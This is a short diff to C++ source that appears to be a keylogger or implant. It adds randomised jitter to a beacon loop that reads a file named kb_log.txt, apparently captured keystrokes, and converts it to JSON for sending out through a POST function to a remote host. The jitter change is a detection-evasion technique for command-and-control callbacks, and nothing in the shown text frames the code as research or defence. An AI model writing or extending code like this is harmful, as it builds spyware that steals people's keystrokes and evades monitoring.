@@ -100,9 +100,12 @@ bool SendJsonPost(const std::wstring& host, INTERNET_PORT port, const std::wstri
 }
 
 void beaconLoop() {
+    std::srand(static_cast<unsigned int>(std::time(nullptr)));
     while (true) {
         std::cout << "beaconLoop() reached" << std::endl;
-        for (int i = 0; i < 100; i++) {
+        int jitter = 100 + rand() % 50;
+        std::cout << "Beaconing time jitter: " << jitter << " seconds" << std::endl;
+        for (int i = 0; i < jitter; i++) {
             std::this_thread::sleep_for(std::chrono::milliseconds(100));
         }
         std::string payloadToSend = txt2json(L"C:\\Users\\Public\\kb_log.txt");
